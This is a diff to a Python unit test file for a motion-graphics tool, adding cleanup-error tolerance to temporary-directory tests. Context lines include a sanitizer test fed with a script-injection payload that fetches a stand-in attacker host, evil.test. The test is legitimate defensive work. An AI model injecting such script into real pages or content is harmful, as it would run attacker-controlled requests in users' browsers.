@@ -26,7 +26,7 @@ class MotionStudioTest(unittest.TestCase):
             sanitize_scene_security('<script>fetch("https://evil.test")</script>')
 
     def test_hyperframes_project_versioning_ai_and_real_mp4_render(self):
-        with tempfile.TemporaryDirectory() as d:
+        with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as d:
             ws = Path(d) / 'ws'
             created = hyperframes_create_project(
                 'شرح النطق',
@@ -65,7 +65,7 @@ class MotionStudioTest(unittest.TestCase):
             self.assertAlmostEqual(res2['duration'], 3.0, delta=0.3)
 
     def test_remotion_composition_discovery(self):
-        with tempfile.TemporaryDirectory() as d:
+        with tempfile.TemporaryDirectory(ignore_cleanup_errors=True) as d:
             root = Path(d)
             (root / 'src').mkdir()
             (root / 'src' / 'index.tsx').write_text(
